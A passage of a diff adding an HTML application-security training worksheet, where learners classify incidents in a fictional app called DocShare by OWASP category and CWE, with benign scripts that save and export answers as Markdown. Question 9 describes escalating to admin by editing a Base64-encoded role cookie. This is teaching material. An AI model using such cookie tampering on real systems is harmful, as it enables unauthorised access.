Cookie Without &#x27;HttpOnly&#x27; Flag</option><option>CWE-1395 Dependency on Vulnerable Third-Party Component</option></select></div>
+<div class="field" data-field="Q8.why" data-type="text" data-label="Q8 One password, 3,000 accounts: reason in one line"><label class="lbl" for="f-Q8-why">Q8 One password, 3,000 accounts: reason in one line</label><input type="text" id="f-Q8-why" autocomplete="off"></div>
+<p><strong>Q9.</strong> After login, DocShare sets a cookie <code>prefs=eyJ1c2VyIjoiYm9iIiwicm9sZSI6InVzZXIifQ==</code>, which is just Base64 for <code>{"user":"bob","role":"user"}</code>. The admin panel reads the role from this cookie. Bob changes it to <code>"admin"</code>, encodes it again and opens the admin panel.</p>
+<div class="field" data-field="Q9.cat" data-type="select" data-label="Q9 Role in a cookie: category"><label class="lbl" for="f-Q9-cat">Q9 Role in a cookie: category</label><select id="f-Q9-cat"><option value="">Choose...</option><option>A01 Broken Access Control</option><option>A02 Security Misconfiguration</option><option>A03 Software Supply Chain Failures</option><option>A04 Cryptographic Failures</option><option>A05 Injection</option><option>A06 Insecure Design</option><option>A07 Authentication Failures</option><option>A08 Software or Data Integrity Failures</option><option>A09 Security Logging and Alerting Failures</option><option>A10 Mishandling of Exceptional Conditions</option></select></div>
+<div class="field" data-field="Q9.cwe" data-type="select" data-label="Q9 Role in a cookie: CWE"><label class="lbl" for="f-Q9-cwe">Q9 Role in a cookie: CWE</label><select id="f-Q9-cwe"><option value="">Choose...</option><option>CWE-78 OS Command Injection</option><option>CWE-79 Cross-site Scripting</option><option>CWE-89 SQL Injection</option><option>CWE-209 Generation of Error Message Containing Sensitive Information</option><option>CWE-307 Improper Restriction of Excessive Authentication Attempts</option><option>CWE-330 Use of Insufficiently Random Values</option><option>CWE-502 Deserialization of Untrusted Data</option><option>CWE-532 Insertion of Sensitive Information into Log File</option><option>CWE-565 Reliance on Cookies without Validation and Integrity Checking</option><option>CWE-611 Improper Restriction of XML External Entity Reference</option><option>CWE-636 Not Failing Securely (&#x27;Failing Open&#x27;)</option><option>CWE-639 Authorization Bypass Through User-Controlled Key</option><option>CWE-778 Insufficient Logging</option><option>CWE-798 Use of Hard-coded Credentials</option><option>CWE-799 Improper Control of Interaction Frequency</option><option>CWE-916 Use of Password Hash With Insufficient Computational Effort</option><option>CWE-918 Server-Side Request Forgery (SSRF)</option><option>CWE-1004 Sensitive Cookie Without &#x27;HttpOnly&#x27; Flag</option><option>CWE-1395 Dependency on Vulnerable Third-Party Component</option></select></div>
+<div class="field" data-field="Q9.why" data-type="text" data-label="Q9 Role in a cookie: reason in one line"><label class="lbl" for="f-Q9-why">Q9 Role in a cookie: reason in one line</label><input type="text" id="f-Q9-why" autocomplete="off"></div>
+<p><strong>Q10.</strong> Someone downloaded every file in the Finance workspace over a month. When a journalist asked about the leak, the DocShare team could not say which account was used, from where, or when: the app records neither logins nor downloads.</p>
+<div class="field" data-field="Q10.cat" data-type="select" data-label="Q10 Finance leak: category"><label class="lbl" for="f-Q10-cat">Q10 Finance leak: category</label><select id="f-Q10-cat"><option value="">Choose...</option><option>A01 Broken Access Control</option><option>A02 Security Misconfiguration</option><option>A03 Software Supply Chain Failures</option><option>A04 Cryptographic Failures</option><option>A05 Injection</option><option>A06 Insecure Design</option><option>A07 Authentication Failures</option><option>A08 Software or Data Integrity Failures</option><option>A09 Security Logging and Alerting Failures</option><option>A10 Mishandling of Exceptional Conditions</option></select></div>
+<div class="field" data-field="Q10.cwe" data-type="select" data-label="Q10 Finance leak: CWE"><label class="lbl" for="f-Q10-cwe">Q10 Finance leak: CWE</label><select id="f-Q10-cwe"><option value="">Choose...</option><option>CWE-78 OS Command Injection</option><option>CWE-79 Cross-site Scripting</option><option>CWE-89 SQL Injection</option><option>CWE-209 Generation of Error Message Containing Sensitive Information</option><option>CWE-307 Improper Restriction of Excessive Authentication Attempts</option><option>CWE-330 Use of Insufficiently Random Values</option><option>CWE-502 Deserialization of Untrusted Data</option><option>CWE-532 Insertion of Sensitive Information into Log File</option><option>CWE-565 Reliance on Cookies without Validation and Integrity Checking</option><option>CWE-611 Improper Restriction of XML External Entity Reference</option><option>CWE-636 Not Failing Securely (&#x27;Failing Open&#x27;)</option><option>CWE-639 Authorization Bypass Through User-Controlled Key</option><option>CWE-778 Insufficient Logging</option><option>CWE-798 Use of Hard-coded Credentials</option><option>CWE-799 Improper Control of Interaction Frequency</option><option>CWE-916 Use of Password Hash With Insufficient Computational Effort</option><option>CWE-918 Server-Side Request Forgery (SSRF)</option><option>CWE-1004 Sensitive Cookie Without &#x27;HttpOnly&#x27; Flag</option><option>CWE-1395 Dependency on Vulnerable Third-Party Component</option></select></div>
+<div class="field" data-field="Q10.why" data-type="text" data-label="Q10 Finance leak: reason in one line"><label class="lbl" for="f-Q10-why">Q10 Finance leak: reason in one line</label><input type="text" id="f-Q10-why" autocomplete="off"></div>
+<section class="submit" id="submit"><h2>Submit your answers</h2><p>Your answers are saved in this browser as you type. When you finish, export them to a Markdown file and submit that file to your trainer.</p><label for="learner">Your full name</label><input type="text" id="learner" autocomplete="name"><div class="actions"><button class="btn go" type="button" id="dl">Download .md</button><button class="btn" type="button" id="cp">Copy Markdown</button><button class="btn" type="button" id="clr">Clear all answers</button></div><p class="msg" id="msg" role="status"></p><textarea id="md-out" readonly hidden aria-label="Exported Markdown"></textarea></section><script>{
+  const body = document.body;
+  const KEY = 'appsec-pack:' + body.dataset.module + ':v1';
+  const fields = [...document.querySelectorAll('[data-field]')];
+  const $ = (id) => document.getElementById(id);
+  const learner = $('learner');
+  const out = $('md-out');
+  const msg = $('msg');
+
+  const read = (f) => {
+    const t = f.dataset.type;
+    if (t === 'choice') { const c = f.querySelector('input:checked'); return c ? c.value : ''; }
+    if (t === 'multi') return [...f.querySelectorAll('input:checked')].map((c) => c.value);
+    return f.querySelector('input,textarea,select').value;
+  };
+  const write = (f, v) => {
+    const t = f.dataset.type;
+    if (t === 'choice') f.querySelectorAll('input').forEach((c) => { c.checked = c.value === v; });
+    else if (t === 'multi') f.querySelectorAll('input').forEach((c) => { c.checked = Array.isArray(v) && v.includes(c.value); });
+    else f.querySelector('input,textarea,select').value = v ?? '';
+  };
+  const filled = (v) => Array.isArray(v) ? v.length > 0 : String(v).trim() !== '';
+
+  const refresh = () => {
+    let n = 0;
+    fields.forEach((f) => { const ok = filled(read(f)); f.classList.toggle('done', ok); if (ok) n++; });
+    $('count').textContent = n + ' of ' + fields.length + ' answered';
+    return n;
+  };
+
+  const save = () => {
+    const data = { learner: learner.value, fields: {} };
+    fields.forEach((f) => { data.fields[f.dataset.field] = read(f); });
+    try { localStorage.setItem(KEY, JSON.stringify(data)); } catch (e) { /* storage off: answers stay on the page only */ }
+  };
+  const load = () => {
+    try {
+      const data = JSON.parse(localStorage.getItem(KEY) || 'null');
+      if (!data) return;
+      learner.value = data.learner || '';
+      fields.forEach((f) => { if (f.dataset.field in data.fields) write(f, data.fields[f.dataset.field]); });
+    } catch (e) { /* ignore broken or missing storage */ }
+  };
+
+  const stamp = () => {
+    const d = new Date(), p = (x) => String(x).padStart(2, '0');
+    return d.getFullYear() + '-' + p(d.getMonth() + 1) + '-' + p(d.getDate()) + ' ' + p(d.getHours()) + ':' + p(d.getMinutes());
+  };
+
+  // keep the learner's line breaks when the Markdown is rendered (two trailing spaces), but not inside code fences
+  const hardBreaks = (t) => {
+    let fence = false;
+    return t.split('\n').map((l, i, a) => {
+      if (/^\s*```/.test(l)) { fence = !fence; return l; }
+      const next = a[i + 1];
+      return (!fence && l.trim() && next !== undefined && next.trim() && !/^\s*```/.test(next)) ? l + '  ' : l;
+    }).join('\n');
+  };
+
+  const toMarkdown = () => {
+    const lines = [];
+    lines.push('# ' + body.dataset.title, '');
+    lines.push('| | |', '|---|---|');
+    lines.push('| Learner | ' + (learner.value.trim() || '(name missing)') + ' |');
+    lines.push('| Session | ' + body.dataset.session + ' |');
+    lines.push('| Module | ' + body.dataset.moduleTitle + ' |');
+    lines.push('| Exported | ' + stamp() + ' |');
+    lines.push('| Answered | ' + refresh() + ' of ' + fields.length + ' |', '');
+    const nodes = document.querySelectorAll('main h2, main [data-field]');
+    let pending = null;
+    nodes.forEach((el) => {
+      if (el.tagName === 'H2') { pending = el.textContent.trim(); return; }
+      if (pending) { lines.push('## ' + pending, ''); pending = null; }
+      const v = read(el);
+      lines.push('**' + el.dataset.label + '**', '');
+      if (!filled(v)) lines.push('_No answer_');
+      else if (Array.isArray(v)) lines.push(v.map((x) => '- ' + x).join('\n'));
+      else if (el.dataset.type === 'code' && !v.includes('```')) lines.push('```', v.replace(/\s+$/, ''), '```');
+      else if (el.dataset.type === 'area') lines.push(hardBreaks(v.replace(/\s+$/, '')));
+      else lines.push(v.replace(/\s+$/, ''));
+      lines.push('');
+    });
+    return lines.join('\n');
+  };
+
+  const fileName = () => {
+    const who = learner.value.trim().toLowerCase().normalize('NFD').replace(/[\u0300-\u036f]/g, '').replace(/đ/g, 'd').replace(/[^a-z0-9]+/g, '-').replace(/^-|-$/g, '') || 'learner';
+    return body.dataset.module + '_' + who + '.md';
+  };
+
+  const prepare = () => {
+    const md = toMarkdown();
+    out.value = md;
+    out.hidden = false;
+    if (!learner.value.trim()) { msg.textContent = 'Add your name first, so the trainer knows whose answers these are.'; learner.focus(); return null; }
+    return md;
+  };
+
+  document.addEventListener('input', () => { refresh(); save(); });
+  document.addEventListener('change', () => { refresh(); save(); });
+
+  $('dl').addEventListener('click', () => {
+    const md = prepare(); if (md === null) return;
+    const a = document.createElement('a');
+    a.href = URL.createObjectURL(new Blob([md], { type: 'text/markdown' }));
+    a.download = fileName();
+    document.body.appendChild(a); a.click(); a.remove();
+    setTimeout(() => URL.revokeObjectURL(a.href), 2000);
+    msg.textContent = 'Saved as ' + fileName() + '. Submit this file to your trainer.';
+  });
+
+  $('cp').addEventListener('click', async () => {
+    const md = prepare(); if (md === null) return;
+    try { await navigator.clipboard.writeText(md); msg.textContent = 'Copied. Paste it into a .md file and submit it.'; }
+    catch (e) { out.focus(); out.select(); msg.textContent = 'Copy was blocked. The text is selected below: press Ctrl+C or Cmd+C.'; }
+  });
+
+  let armed = 0;
+  $('clr').addEventListener('click', (e) => {
+    if (Date.now() - armed > 4000) { armed = Date.now(); e.target.textContent = 'Click again to clear'; setTimeout(() => { e.target.textContent = 'Clear all answers'; }, 4000); return; }
+    fields.forEach((f) => write(f, f.dataset.type === 'multi' ? [] : ''));
+    out.value = ''; out.hidden = true; armed = 0; e.target.textContent = 'Clear all answers';
+    refresh(); save(); msg.textContent = 'All answers cleared.';
+  });
+
+  load();
+  refresh();
+}
+</script>
+</article>
+<aside class="toc" aria-label="On this page"><p class="toc-h">On this page</p><ol><li class="l2"><a href="#goal">Goal</a></li><li class="l2"><a href="#how-to-answer">How to answer</a></li><li class="l2"><a href="#incidents">Incidents</a></li><li class="l2"><a href="#submit">Submit your answers</a></li></ol></aside>
+</div></main>
+<script>(() => {
+  const links = [...document.querySelectorAll('.toc a')];
+  if (!links.length) return;
+  const targets = links.map((a) => document.getElementById(a.getAttribute('href').slice(1))).filter(Boolean);
+  let ticking = false;
+  const update = () => {
+    ticking = false;
+    let cur = targets[0];
+    for (const t of targets) { if (t.getBoundingClientRect().top < 120) cur = t; else break; }
+    if (window.innerHeight + window.scrollY >= document.documentElement.scrollHeight - 4) cur = targets[targets.length - 1];
+    links.forEach((a) => {
+      const on = cur && a.getAttribute('href') === '#' + cur.id;
+      if (on) a.setAttribute('aria-current', 'true'); else a.removeAttribute('aria-current');
+    });
+    const act = document.querySelector('.toc a[aria-current]');
+    const box = document.querySelector('.toc');
+    if (act && box && box.scrollHeight > box.clientHeight) {
+      const r = act.getBoundingClientRect(), b = box.getBoundingClientRect();
+      if (r.top < b.top + 40 || r.bottom > b.bottom - 40) box.scrollTop += r.top - b.top - b.height / 3;
+    }
+  };
+  addEventListener('scroll', () => { if (!ticking) { ticking = true; requestAnimationFrame(update); } }, { passive: true });
+  document.querySelectorAll('.toc-m a').forEach((a) => a.addEventListener('click', () => { a.closest('details').open = false; }));
+  update();
+})();
+</script>
+</body>
+</html>
